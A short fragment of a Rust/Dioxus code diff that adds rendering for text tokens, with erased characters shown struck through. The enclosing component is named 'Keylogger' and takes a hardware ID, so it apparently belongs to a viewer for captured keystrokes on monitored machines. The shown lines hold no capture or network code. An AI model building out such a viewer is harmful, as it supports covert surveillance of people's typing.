+                                    BlockType::Unknown => rsx! {
+                                        div {
+                                            class: "text-[13px] text-[#fbbf24] whitespace-pre-wrap pl-3 ml-1.5 font-mono leading-relaxed opacity-60",
+                                            for token in content {
+                                                match token {
+                                                    TextToken::Normal(t) => rsx!{ span { "{t}" } },
+                                                    TextToken::Erased(t) => rsx!{ span { class: "line-through text-red-500/70 mx-0.5", "{t}" } }
+                                                }
+                                            }
+                                        }
+                                    }
+                                }
+                            }
                         }
                     }
                 }
@@ -356,3 +742,4 @@ pub fn Keylogger(hwid: String) -> Element {
         }
     }
 }
+
